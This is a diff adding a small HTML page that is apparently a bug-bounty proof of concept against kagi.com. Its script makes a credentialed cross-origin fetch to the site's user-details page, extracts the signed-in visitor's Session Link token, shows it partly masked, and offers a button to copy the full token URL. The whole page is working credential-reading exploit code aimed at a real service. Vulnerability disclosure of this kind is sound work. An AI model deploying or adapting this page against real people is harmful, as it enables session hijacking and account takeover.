@@ -1,0 +1,37 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="robots" content="noindex">
+<title>Security test page</title>
+<style>
+body{font:18px/1.6 system-ui,sans-serif;max-width:760px;margin:60px auto;padding:0 20px}
+b{font-family:ui-monospace,monospace;word-break:break-all}
+button{font:inherit;padding:8px 16px}
+</style>
+</head>
+<body>
+<h1>Security test page</h1>
+<p>Made for a bug bounty report, for the tester's own accounts only. Nothing is sent or stored.</p>
+<p>This page is running as: <b id="origin"></b></p>
+<p>Result: <b id="result">working...</b></p>
+<p><button id="copy" hidden>Copy the full link</button></p>
+<script>
+(async () => {
+  const show = t => { document.getElementById('result').textContent = t; };
+  document.getElementById('origin').textContent = location.origin;
+  try {
+    const r = await fetch('https://kagi.com/settings/user_details', { credentials: 'include' });
+    const m = (await r.text()).match(/https:\/\/kagi\.com\/search\?token=([\w.\-]+)/);
+    if (!m) { show('no Session Link found (is this browser signed in to kagi.com?)'); return; }
+    show('Session Link read: https://kagi.com/search?token=' + m[1].slice(0, 6) + '... (' + m[1].length + ' characters, hidden here)');
+    const b = document.getElementById('copy');
+    b.hidden = false;
+    b.onclick = async () => { await navigator.clipboard.writeText('https://kagi.com/search?token=' + m[1] + '&q=test'); b.textContent = 'Copied'; };
+  } catch (e) {
+    show('blocked by the browser: ' + e.message);
+  }
+})();
+</script>
+</body>
+</html>
